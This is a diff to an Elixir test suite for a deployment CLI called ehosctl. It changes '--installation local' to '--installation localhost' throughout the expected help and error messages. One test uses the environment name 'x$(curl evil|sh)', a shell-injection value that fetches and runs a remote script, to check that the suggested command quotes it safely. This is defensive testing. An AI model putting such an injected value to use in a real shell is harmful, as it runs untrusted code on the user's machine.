@@ -27,7 +27,7 @@ defmodule Ehosctl.DeployBuildTest do
                   "  Type                   ephemeral\n  Application            ledger\n  Environment template   small\n" <>
                   "  Expires                5 November 2026, 09:00 UTC\n"
   @stays "The ephemeral environment ledger-try, which ehosctl created for the deployment, " <>
-           "stays until it expires. `ehosctl env remove ledger-try --installation local` removes " <>
+           "stays until it expires. `ehosctl env remove ledger-try --installation localhost` removes " <>
            "it sooner.\n"
   @at_application "This application has the maximum number of ephemeral environments: 3. " <>
                     "Remove one, then try again."
@@ -81,7 +81,7 @@ defmodule Ehosctl.DeployBuildTest do
                Authority digest   sha256:c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3
 
              Next:
-               ehosctl apps history ledger --env staging --installation local
+               ehosctl apps history ledger --env staging --installation localhost
              """
 
       assert requests(provider) == [
@@ -180,7 +180,7 @@ defmodule Ehosctl.DeployBuildTest do
           "characters, or latest with --ref.\n" <>
           "What to do:\n" <>
           "  See the ids of the builds:\n" <>
-          "  ehosctl builds list ledger --installation local"
+          "  ehosctl builds list ledger --installation localhost"
 
       refused = [
         {["--build", @build, "--image", @image],
@@ -235,7 +235,7 @@ defmodule Ehosctl.DeployBuildTest do
       assert stderr ==
                "ehosctl: No build of ledger matches.\nWhat to do:\n" <>
                  "  To see the builds of the application, run:\n" <>
-                 "  ehosctl builds list ledger --installation local\n"
+                 "  ehosctl builds list ledger --installation localhost\n"
 
       answer(provider, 422, %{
         "error" => "repository_required",
@@ -273,7 +273,7 @@ defmodule Ehosctl.DeployBuildTest do
                   "an ephemeral environment of ledger first. Then promote it.\nWhat to do:\n" <>
                   "  To promote it, run:\n" <>
                   "  ehosctl promote ledger --candidate DEPLOYMENT --env production " <>
-                  "--installation local\n"}
+                  "--installation localhost\n"}
     end
 
     test "says to promote, without the command, when the application's name holds a character a terminal acts on",
@@ -355,7 +355,7 @@ defmodule Ehosctl.DeployBuildTest do
                   "  Deploy without --no-role-bindings, or deploy to another environment that you " <>
                   "create with --no-role-bindings.\n" <>
                   "  ehosctl env create ENVIRONMENT --app ledger --no-role-bindings " <>
-                  "--installation local\n"}
+                  "--installation localhost\n"}
 
       # The environment template given is kept in the command offered.
       {2, "", stderr} =
@@ -366,7 +366,7 @@ defmodule Ehosctl.DeployBuildTest do
 
       assert stderr =~
                "  ehosctl env create ENVIRONMENT --app ledger --template 'small team' " <>
-                 "--no-role-bindings --installation local\n"
+                 "--no-role-bindings --installation localhost\n"
 
       assert FakeProvider.requests(provider, "POST /api/v1/environments") == []
       assert requests(provider) == []
@@ -457,7 +457,7 @@ defmodule Ehosctl.DeployBuildTest do
                  "! EHOS did not confirm that it made ledger-try without the role entries and " <>
                  "the people agreement of the environment template.\n  This version of EHOS may " <>
                  "not know --no-role-bindings. Run `ehosctl role-bindings list --installation " <>
-                 "local` to see the role bindings in it.\n"
+                 "localhost` to see the role bindings in it.\n"
     end
 
     test "--json --no-role-bindings prints no warning when EHOS does not say it left them out",
@@ -531,7 +531,7 @@ defmodule Ehosctl.DeployBuildTest do
                 ledger-pr-12  ledger       5 November 2026, 09:00 UTC  <none>
                 What to do:
                   To remove one, run:
-                  ehosctl env remove ENVIRONMENT --installation local
+                  ehosctl env remove ENVIRONMENT --installation localhost
                 """}
 
       {1, "", stderr} = ehosctl(create_env("ledger-try", ["--json"]), opts)
@@ -552,7 +552,7 @@ defmodule Ehosctl.DeployBuildTest do
                [
                  "The ephemeral environment x$(curl evil|sh), which ehosctl created for the " <>
                    "deployment, stays until it expires. `ehosctl env remove 'x$(curl evil|sh)' " <>
-                   "--installation local` removes it sooner.",
+                   "--installation localhost` removes it sooner.",
                  ""
                ]
     end
@@ -592,7 +592,7 @@ defmodule Ehosctl.DeployBuildTest do
                  "message" =>
                    "The quota has no room.\nThe ephemeral environment ledger-try, which ehosctl " <>
                      "created for the deployment, stays until it expires. `ehosctl env " <>
-                     "remove ledger-try --installation local` removes it sooner.",
+                     "remove ledger-try --installation localhost` removes it sooner.",
                  "created_environment" => @created
                }
              }
@@ -720,7 +720,7 @@ defmodule Ehosctl.DeployBuildTest do
                   "the environment if it does not exist, then deploy without --create-env.\n" <>
                   "What to do:\n  If the environment does not exist, create it:\n" <>
                   "  ehosctl env create ledger-try --app ledger --template small " <>
-                  "--installation local\n"}
+                  "--installation localhost\n"}
 
       {3, "", stderr} = ehosctl(create_env("ledger-try", ["--no-role-bindings"]), opts)
       assert stderr =~ "\n  ehosctl env create ledger-try --app ledger --no-role-bindings "
@@ -755,14 +755,14 @@ defmodule Ehosctl.DeployBuildTest do
          "--create-env works only with --build.\n" <>
            "What to do:\n" <>
            "  Deploy a build with --build, or create the environment first:\n" <>
-           "  ehosctl env create staging --app ledger --installation local"},
+           "  ehosctl env create staging --app ledger --installation localhost"},
         {["--manifest", file, "--image", @image, "--create-env", "--template", "small team"] ++
            ["--no-role-bindings"],
          "--create-env works only with --build.\n" <>
            "What to do:\n" <>
            "  Deploy a build with --build, or create the environment first:\n" <>
            "  ehosctl env create staging --app ledger --template 'small team' " <>
-           "--no-role-bindings --installation local"},
+           "--no-role-bindings --installation localhost"},
         {["--manifest", file, "--image", @image, "--template", "small"],
          "--template works only with --build and --create-env. Remove --template."},
         {["--build", @build, "--template", "small"],
@@ -804,7 +804,7 @@ defmodule Ehosctl.DeployBuildTest do
                Authority digest   sha256:c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3
 
              Next:
-               ehosctl apps history ledger --env staging --installation local
+               ehosctl apps history ledger --env staging --installation localhost
              """
 
       assert stderr ==
